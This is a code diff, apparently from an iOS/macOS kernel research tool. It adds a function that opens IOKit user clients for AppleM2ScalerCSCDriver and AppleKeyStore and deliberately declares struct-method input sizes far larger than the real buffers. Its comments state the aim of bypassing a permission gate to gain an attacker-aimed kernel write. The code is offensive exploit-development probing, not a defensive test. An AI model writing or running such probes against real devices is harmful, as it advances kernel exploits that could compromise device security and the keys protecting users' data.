@@ -413,6 +413,46 @@ NSString *ModScalerLayout(void) {
     return out;
 }
 
+// ---- size-descriptor mismatch probe ----------------------------------------
+// The permission gate (0xe00002c7) sits in front of the write selectors, so
+// they cannot be called directly.  But IOConnectCallStructMethod takes the size
+// from US: if the declared size is larger than the buffer we actually own, the
+// kernel copies `size` bytes out of our heap - and if the driver then treats
+// any of those bytes as a pointer, an offset or a length, we get a kernel write
+// we aim from userspace.  This declares sizes far beyond the real buffer.
+NSString *ModSizeMismatch(void) {
+    NSMutableString *out = [NSMutableString string];
+    const char *names[] = {"AppleM2ScalerCSCDriver", "AppleKeyStore"};
+    const size_t real[] = {8, 16, 32, 64};
+    const size_t declared[] = {64, 256, 1024, 4096, 0x10000, 0x100000};
+    for (int n = 0; n < 2; n++) {
+        io_connect_t c = 0;
+        int r = openUserClient(names[n], 0, &c);
+        if (r != 0) continue;
+        [out appendFormat:@"%@: OPEN\n", [NSString stringWithUTF8String:names[n]]];
+        for (int ri = 0; ri < 4; ri++) {
+            for (int di = 0; di < 6; di++) {
+                size_t rn = real[ri], dn = declared[di];
+                if (dn <= rn) continue;
+                uint8_t *buf = (uint8_t *)calloc(1, rn);
+                if (!buf) break;
+                for (size_t i = 0; i < rn; i += 8)
+                    *(uint64_t *)(buf + i) = 0xC0DE000000000000ULL + (i / 8) + 1;
+                size_t outn = 4096;
+                uint8_t *ob = (uint8_t *)calloc(1, outn);
+                kern_return_t kr = IOConnectCallStructMethod(c, 11, buf, dn, ob, &outn);
+                int nz = 0;
+                for (size_t i = 0; i < outn; i++) if (ob[i]) nz++;
+                [out appendFormat:@"real=%zu declared=%zu -> kr=%#x out=%zu B nz=%d\n",
+                    rn, dn, kr, outn, nz];
+                free(buf); free(ob);
+            }
+        }
+        IOServiceClose(c);
+    }
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -441,6 +481,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"scaler types"])         return ModM2ScalerTypes();
     if ([name hasPrefix:@"scaler drive"])         return ModScalerDrive();
     if ([name hasPrefix:@"scaler layout"])        return ModScalerLayout();
+    if ([name hasPrefix:@"size mismatch"])        return ModSizeMismatch();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
